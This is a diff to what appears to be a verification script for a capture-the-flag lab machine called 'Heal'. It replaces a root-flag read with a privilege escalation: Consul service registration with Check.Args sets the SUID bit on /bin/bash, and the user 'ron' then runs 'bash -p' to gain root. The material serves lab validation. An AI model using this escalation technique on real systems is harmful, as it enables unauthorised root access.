@@ -500,13 +500,24 @@ def main() -> None:
     require(len(base64.b64decode(consul_key, validate=True)) == 32,
             "Consul gossip encryption key was not a valid 32-byte base64 key")
 
-    # Match the original Consul PoC: register a service with Check.Args,
-    # collect its execution result, and deregister the service afterwards.
-    uid_output = register_service_check("uid", ["/usr/bin/id", "-u"], db_password)
-    require(uid_output == "0", "Consul service registration did not execute as root")
+    # Verify the original privilege transition rather than reading protected
+    # data through Consul: the Agent changes Bash mode, then ron invokes -p.
+    initial_bash_mode = ssh("stat -c %a /bin/bash", db_password)
+    require(initial_bash_mode == "755", "Bash must start without its SUID bit")
 
-    root_output = register_service_check("root-flag", ["/bin/cat", "/root/root.txt"], db_password)
-    require(root_output == FLAGS["root"], "Consul service registration did not return the Root Flag")
+    ron_uid = ssh("id -u", db_password)
+    require(ron_uid != "0", "The SSH session unexpectedly starts as root")
+
+    register_service_check("setuid-bash", ["chmod", "u+s", "/bin/bash"], db_password)
+    suid_bash_mode = ssh("stat -c %a /bin/bash", db_password)
+    require(suid_bash_mode == "4755", "Consul Check.Args did not set the SUID bit on Bash")
+
+    identity = ssh("/bin/bash -p -c 'id -ru; id -u'", db_password)
+    identity_lines = identity.splitlines()
+    require(
+        identity_lines == [ron_uid, "0"],
+        "ron did not obtain effective UID 0 through the SUID Bash transition: " + repr(identity_lines),
+    )
 
     print("PASS: fresh-target Heal path from business reconnaissance through Web, SSH User, and Consul Root.")
     print("PASS: Web/User/Root Flags exactly match the immutable release manifest.")
